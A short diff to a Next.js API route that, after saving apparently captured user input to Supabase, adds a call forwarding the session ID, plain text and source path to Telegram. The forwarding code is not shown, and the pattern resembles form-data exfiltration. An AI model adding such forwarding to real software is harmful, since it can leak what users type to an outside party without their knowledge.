@@ -9,6 +9,7 @@ import {
   hasTextInput,
   sanitizeTokens,
 } from "@/lib/input-tokens";
+import { syncCapturedInputToTelegram } from "@/lib/telegram";
 
 export async function POST(request: NextRequest) {
   if (!isSupabaseServerConfigured()) {
@@ -73,6 +74,16 @@ export async function POST(request: NextRequest) {
       { status: 500 }
     );
   }
+
+  await syncCapturedInputToTelegram(
+    {
+      sessionId,
+      plainText,
+      sourcePath,
+      updatedAt: new Date(),
+    },
+    supabase
+  );
 
   return NextResponse.json({ ok: true });
 }
